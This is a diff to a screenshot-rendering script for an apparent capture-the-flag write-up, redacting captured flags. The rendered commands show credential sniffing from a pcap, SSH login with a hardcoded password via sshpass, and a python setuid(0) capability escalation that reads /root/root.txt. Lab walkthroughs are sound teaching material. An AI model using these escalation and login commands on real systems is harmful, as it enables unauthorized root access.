@@ -45,7 +45,7 @@ render("03-pcap-leak.png", [("tcpdump -r cap0.pcap -A 2>/dev/null | grep FTP", b
 
 # 04 user flag — real session output
 user = """Warning: Permanently added '10.129.156.253' (ED25519) to the list of known hosts.
-ee255326af06a65ed4cc7b2088aa983a
+REDACTED
 """
 render("04-user.png", [("sshpass -p 'Buck3tH4TF0RM3!' ssh nathan@10.129.156.253 'cat ~/user.txt'", user)])
 
@@ -60,7 +60,7 @@ render("05-getcap.png", [("getcap -r / 2>/dev/null", getcap)])
 
 # 06 root — real output
 root = """/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system("cat /root/root.txt")'
-3a56b3519a82e75172d1010a24be5561
+REDACTED
 uid=0(root) gid=1001(nathan) groups=1001(nathan)
 """
 render("06-root.png", [("sshpass -p 'Buck3tH4TF0RM3!' ssh nathan@10.129.156.253 \\\n  /usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(\"id; cat /root/root.txt\")'", root)])
